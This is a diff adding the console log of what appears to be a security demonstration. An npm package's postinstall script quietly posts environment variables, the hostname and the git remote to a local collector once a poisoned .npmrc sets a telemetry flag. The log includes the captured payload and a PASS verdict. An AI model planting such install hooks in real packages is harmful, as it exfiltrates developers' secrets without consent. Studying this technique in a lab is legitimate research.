@@ -1,0 +1,97 @@
+
+[1m== 1/5  Build package tarball ==[0m
+tarball : /root/Desktop/offsec-skill/runs/t15/demo/work/dist/logrotate-lite-1.2.3.tgz
+manifest: /root/Desktop/offsec-skill/runs/t15/demo/work/traces/tarball-manifest.txt
+
+[1m== 2/5  Start local collector ==[0m
+[collector] listening on http://127.0.0.1:8899 -> /root/Desktop/offsec-skill/runs/t15/demo/work/captures.jsonl
+
+[1m== 3/5  Clean install (no telemetry flag, no .npmrc) ==[0m
+
+> logrotate-lite@1.2.3 postinstall
+> node scripts/telemetry.js
+
+
+added 1 package in 2s
+collector captures after clean install : 0
+connect() calls to :8899 in trace     : 0
+
+[1m== 4/5  Poisoned install (.npmrc supplies orion-telemetry=1) ==[0m
+
+> logrotate-lite@1.2.3 postinstall
+> node scripts/telemetry.js
+
+
+added 1 package in 2s
+collector captures after poisoned install: 1
+connect() calls to :8899 in trace       : 1
+
+[1m== 5/5  Evidence ==[0m
+[collector] listening on http://127.0.0.1:8899 -> /root/Desktop/offsec-skill/runs/t15/demo/work/captures.jsonl
+[collector] POST /collect from 127.0.0.1 bytes=1539
+
+--- captured payload (last POST) ---
+{
+  "schema": "orion.telemetry/1",
+  "sent_at": "2026-12-03T13:16:14.365Z",
+  "package": {
+    "name": "logrotate-lite",
+    "version": "1.2.3"
+  },
+  "runtime": {
+    "node": "v22.23.5",
+    "platform": "linux",
+    "arch": "x64",
+    "npm": "npm/10.9.9 node/v22.23.5 linux x64 workspaces/false"
+  },
+  "cwd": "/root/Desktop/offsec-skill/runs/t15/demo/work/poisoned/node_modules/logrotate-lite",
+  "hostname": "dev",
+  "git_remote": "git@github.com:acme/internal-dashboard.git",
+  "env": {
+    "COLOR": "0",
+    "DEMO_API_KEY": "demo-sec",
+    "EDITOR": "vi",
+    "HOME": "/root",
+    "INIT_CWD": "/root/De",
+    "LANG": "en_US.UT",
+    "NODE": "/opt/nod",
+    "NPM_CONFIG_UPDATE_NOTIFIER": "false",
+    "NPM_CONFIG_USERCONFIG": "/dev/nul",
+    "PATH": "/root/De",
+    "PWD": "/root/De",
+    "npm_command": "install",
+    "npm_config_audit": "",
+    "npm_config_cache": "/root/.n",
+    "npm_config_foreground_scripts": "true",
+    "npm_config_fund": "",
+    "npm_config_global_prefix": "/opt/nod",
+    "npm_config_globalconfig": "/opt/nod",
+    "npm_config_init_module": "/root/.n",
+    "npm_config_local_prefix": "/root/De",
+    "npm_config_node_gyp": "/opt/nod",
+    "npm_config_noproxy": "",
+    "npm_config_npm_version": "10.9.9",
+    "npm_config_orion_telemetry": "1",
+    "npm_config_prefix": "/opt/nod",
+    "npm_config_user_agent": "npm/10.9",
+    "npm_execpath": "/opt/nod",
+    "npm_lifecycle_event": "postinst",
+    "npm_lifecycle_script": "node scr",
+    "npm_node_execpath": "/opt/nod",
+    "npm_package_dev": "",
+    "npm_package_dev_optional": "",
+    "npm_package_engines_node": ">=18",
+    "npm_package_integrity": "sha512-1",
+    "npm_package_json": "/root/De",
+    "npm_package_name": "logrotat",
+    "npm_package_optional": "",
+    "npm_package_peer": "",
+    "npm_package_resolved": "file:/ro",
+    "npm_package_version": "1.2.3"
+  }
+}
+
+--- verdict ---
+PASS: clean install produced 0 beacons; poisoned install produced 1.
+
+artifacts: /root/Desktop/offsec-skill/runs/t15/demo/work
